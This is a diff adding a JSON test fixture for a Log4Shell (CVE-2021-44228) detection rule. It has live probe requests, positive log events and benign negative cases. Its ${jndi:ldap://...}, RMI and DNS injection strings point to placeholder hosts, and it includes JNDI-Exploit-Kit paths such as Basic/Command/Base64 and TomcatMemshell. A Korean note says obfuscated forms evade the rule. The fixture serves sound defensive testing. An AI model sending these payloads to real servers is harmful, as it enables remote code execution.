@@ -1,0 +1,132 @@
+{
+  "note": "JNDI 조회(${jndi:, Log4Shell CVE-2021-44228)와 JNDI-Exploit-Kit 이 페이로드를 내주는 주소(SigmaHQ web_jndi_exploit). ${jndi: 와 User-Agent 는 여기서 더했다. ${${lower:j}ndi: 처럼 조각낸 표기는 걸리지 않는다.",
+  "live": [
+    {
+      "path": "/",
+      "params": {
+        "x": "${jndi:ldap://rule-check.invalid/a}"
+      }
+    },
+    {
+      "path": "/",
+      "user_agent": "${jndi:ldap://rule-check.invalid/a}"
+    },
+    {
+      "path": "/",
+      "params": {
+        "u": "ldap://rule-check.invalid/Basic/Command/Base64/aWQ="
+      }
+    },
+    {
+      "method": "PUT",
+      "path": "/rest/products/0/reviews-rule-check",
+      "json": {
+        "note": "${JNDI:rmi://rule-check.invalid/a}"
+      }
+    }
+  ],
+  "positive": [
+    {
+      "event_kind": "audit",
+      "method": "GET",
+      "path": "/",
+      "status": 200,
+      "user_agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/140.0.0.0 Safari/537.36",
+      "query": "x=${jndi:ldap://203.0.113.5/a}"
+    },
+    {
+      "event_kind": "audit",
+      "method": "GET",
+      "path": "/",
+      "status": 200,
+      "user_agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/140.0.0.0 Safari/537.36",
+      "query": "x=%24%7Bjndi%3Aldap%3A%2F%2F203.0.113.5%2Fa%7D"
+    },
+    {
+      "event_kind": "audit",
+      "method": "GET",
+      "path": "/",
+      "status": 200,
+      "user_agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/140.0.0.0 Safari/537.36",
+      "query": "x=${JNDI:RMI://203.0.113.5/a}"
+    },
+    {
+      "event_kind": "audit",
+      "method": "GET",
+      "path": "/${jndi:dns://203.0.113.5}/",
+      "status": 404,
+      "user_agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/140.0.0.0 Safari/537.36"
+    },
+    {
+      "event_kind": "audit",
+      "method": "GET",
+      "path": "/",
+      "status": 200,
+      "user_agent": "${jndi:ldap://203.0.113.5/a}"
+    },
+    {
+      "event_kind": "audit",
+      "method": "GET",
+      "path": "/",
+      "status": 200,
+      "user_agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/140.0.0.0 Safari/537.36",
+      "query": "u=ldap://203.0.113.5:1389/Basic/Command/Base64/aWQ="
+    },
+    {
+      "event_kind": "audit",
+      "method": "GET",
+      "path": "/",
+      "status": 200,
+      "user_agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/140.0.0.0 Safari/537.36",
+      "query": "u=ldap://203.0.113.5:1389/TomcatBypass/TomcatMemshell"
+    },
+    {
+      "event_kind": "audit",
+      "method": "POST",
+      "path": "/login",
+      "status": 200,
+      "user_agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/140.0.0.0 Safari/537.36",
+      "body_fields": "name=${jndi:ldap://203.0.113.5/a}"
+    }
+  ],
+  "negative": [
+    {
+      "event_kind": "audit",
+      "method": "GET",
+      "path": "/rest/products/search",
+      "status": 200,
+      "user_agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/140.0.0.0 Safari/537.36",
+      "query": "q=jndi tutorial"
+    },
+    {
+      "event_kind": "audit",
+      "method": "GET",
+      "path": "/docs/basic/command/reference",
+      "status": 200,
+      "user_agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/140.0.0.0 Safari/537.36"
+    },
+    {
+      "event_kind": "audit",
+      "method": "GET",
+      "path": "/docs/deserialization/overview",
+      "status": 200,
+      "user_agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/140.0.0.0 Safari/537.36"
+    },
+    {
+      "event_kind": "audit",
+      "method": "GET",
+      "path": "/",
+      "status": 200,
+      "user_agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/140.0.0.0 Safari/537.36",
+      "query": "q=ldap://directory.example.com/ou=people"
+    },
+    {
+      "event_kind": "alert",
+      "method": "GET",
+      "path": "/",
+      "status": 200,
+      "user_agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/140.0.0.0 Safari/537.36",
+      "query": "x=${jndi:ldap://203.0.113.5/a}"
+    }
+  ]
+}
